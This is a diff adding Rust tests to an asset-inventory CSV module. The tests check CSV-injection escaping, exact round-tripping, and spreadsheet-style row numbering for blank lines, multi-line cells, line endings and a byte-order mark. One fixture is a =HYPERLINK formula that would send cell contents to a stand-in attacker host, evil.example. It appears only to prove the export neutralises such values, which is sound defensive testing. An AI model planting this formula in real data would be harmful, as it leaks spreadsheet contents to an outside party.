@@ -252,3 +252,158 @@ fn every_row_has_exactly_as_many_fields_as_the_header() {
     assert_eq!(row(&sample()).len(), header().len());
     assert_eq!(row(&Asset::new("empty")).len(), header().len());
 }
+
+// ---------------------------------------------------------------------------
+// Spreadsheet safety (CSV injection)
+// ---------------------------------------------------------------------------
+
+/// A device note that a spreadsheet would evaluate is exported as text. Before
+/// this, `=HYPERLINK(...)` typed into a note ran, with the rest of the sheet as
+/// its argument, on the machine of whoever opened the export.
+#[test]
+fn a_value_a_spreadsheet_would_evaluate_is_exported_as_text() {
+    let mut a = sample();
+    a.notes = Some("=HYPERLINK(\"https://evil.example/?\"&A2,\"Details\")".into());
+    a.location = Some("+1 cart".into());
+    a.make = Some("@vendor".into());
+    a.model = Some("-5 dead pixels".into());
+    let cells = row(&a);
+    for cell in &cells {
+        assert!(
+            !cell.starts_with(FORMULA_TRIGGERS),
+            "{cell:?} would be evaluated by a spreadsheet"
+        );
+    }
+    assert!(cells.contains(&"'=HYPERLINK(\"https://evil.example/?\"&A2,\"Details\")".to_string()));
+    // Ordinary values are untouched: dates, enums, and text that is just text.
+    assert!(cells.contains(&"2024-08-01".to_string()));
+    assert!(cells.contains(&"laptop".to_string()));
+    assert!(cells.contains(&"CB-0001".to_string()));
+}
+
+/// The escape costs the round trip nothing: whatever was exported imports back
+/// as exactly what it was, including values that already start with `'`.
+#[test]
+fn escaped_values_survive_the_round_trip_exactly() {
+    for note in [
+        "=1+1",
+        "+44 20 7946 0000",
+        "-",
+        "@here",
+        "'=already quoted",
+        "''=twice",
+        "'plain apostrophe",
+        "it's fine",
+        "\t=tabbed",
+    ] {
+        let mut a = sample();
+        a.notes = Some(note.to_string());
+        let (rows, errors) = parse(&write(&[a]));
+        assert!(errors.is_empty(), "{note:?}: {errors:?}");
+        assert_eq!(rows[0].notes.as_deref(), Some(note), "{note:?} drifted");
+    }
+}
+
+/// `escape_cell` and `unescape_cell` are exact inverses, and the escaped form
+/// never starts with a trigger.
+#[test]
+fn escape_and_unescape_are_inverses() {
+    for v in [
+        "", "a", "=", "'=", "''=x", "'", "''", "x=y", "-1", "@", "\r=", "'a",
+    ] {
+        let escaped = escape_cell(v);
+        assert!(!escaped.starts_with(FORMULA_TRIGGERS), "{v:?}");
+        assert_eq!(unescape_cell(&escaped), v, "{v:?}");
+    }
+    // A cell a person typed with a leading apostrophe and no formula after it
+    // is left alone on the way in.
+    assert_eq!(unescape_cell("'00123"), "'00123");
+}
+
+// ---------------------------------------------------------------------------
+// Rows a spreadsheet leaves behind, and counting them like a spreadsheet
+// ---------------------------------------------------------------------------
+
+/// A row whose contents were deleted in a spreadsheet is saved as a row of
+/// empty cells. It is not an error — reporting hundreds of them as "cannot be
+/// matched" buried the real problems and miscounted the rejected rows.
+#[test]
+fn rows_of_empty_cells_are_skipped_like_blank_lines() {
+    let (rows, errors) =
+        parse(b"serial_number,status,notes\nSN-1,repair,\n,,\n , , \nSN-4,exploded,\n,,\n");
+    assert_eq!(rows.len(), 1);
+    assert_eq!(errors.len(), 1, "only the real problem: {errors:?}");
+    assert_eq!(errors[0].line, 5, "and it still names its spreadsheet row");
+}
+
+/// A blank line in the file is a row in a spreadsheet, so the rows after it
+/// are numbered past it. Counting records put every later error one row high.
+#[test]
+fn row_numbers_count_blank_lines_like_a_spreadsheet() {
+    let (_, errors) = parse(b"serial_number,status\nSN-1,repair\n\nSN-3,exploded\n");
+    assert_eq!(errors.len(), 1);
+    assert_eq!(errors[0].line, 4, "{errors:?}");
+
+    // CRLF endings, as Excel writes them, count the same.
+    let (_, errors) = parse(b"serial_number,status\r\nSN-1,repair\r\n\r\nSN-3,exploded\r\n");
+    assert_eq!(errors[0].line, 4, "{errors:?}");
+}
+
+/// A multi-line note is one spreadsheet row, however many lines it takes in
+/// the file, so it must not push the rows after it down.
+#[test]
+fn a_multi_line_cell_is_one_row() {
+    let (rows, errors) = parse(
+        b"serial_number,status,notes\nSN-1,repair,\"cracked\nbezel\nand hinge\"\nSN-2,exploded,\n",
+    );
+    assert_eq!(rows.len(), 1);
+    assert_eq!(rows[0].notes.as_deref(), Some("cracked\nbezel\nand hinge"));
+    assert_eq!(errors.len(), 1);
+    assert_eq!(errors[0].line, 3, "{errors:?}");
+
+    // And a header with a line break inside it does not shift the rows either.
+    let (_, errors) = parse(b"\"serial_number\",\"status\nof device\",status\nSN-1,x,exploded\n");
+    assert_eq!(errors[0].line, 2, "{errors:?}");
+}
+
+/// Classic Mac line endings (a lone CR) carry no line numbers the reader can
+/// use, so rows are counted instead — still header first, from 1.
+#[test]
+fn carriage_return_only_files_are_numbered_by_row() {
+    let (rows, errors) = parse(b"serial_number,status\rSN-1,repair\rSN-2,exploded\r");
+    assert_eq!(rows.len(), 1);
+    assert_eq!(errors.len(), 1);
+    assert_eq!(errors[0].line, 3, "{errors:?}");
+}
+
+/// Excel's "CSV UTF-8" starts the file with a byte-order mark. The first
+/// column — `asset_tag` in Chalk's own export — must still be recognised.
+#[test]
+fn a_byte_order_mark_does_not_hide_the_first_column() {
+    let (rows, errors) = parse(b"\xef\xbb\xbfasset_tag,status\nCB-1,repair\n");
+    assert!(errors.is_empty(), "{errors:?}");
+    assert_eq!(rows[0].asset_tag.as_deref(), Some("CB-1"));
+}
+
+// ---------------------------------------------------------------------------
+// Conformance
+// ---------------------------------------------------------------------------
+
+#[test]
+fn conforms_to_tla_asset_csv_import() {
+    let spec = chalk_formal::Spec::load("AssetCsvImport");
+    spec.assert_strings("ImportableColumns", IMPORTABLE_COLUMNS.iter().copied());
+    spec.assert_strings("ReferenceColumns", REFERENCE_COLUMNS.iter().copied());
+    spec.assert_strings(
+        "FormulaTriggers",
+        FORMULA_TRIGGERS.iter().map(|c| c.to_string()),
+    );
+    for (stored, written) in spec.pairs("EscapeTable") {
+        assert_eq!(escape_cell(&stored), written.as_str(), "escape {stored:?}");
+        assert_eq!(
+            unescape_cell(&written),
+            stored.as_str(),
+            "unescape {written:?}"
+        );
+    }
+}
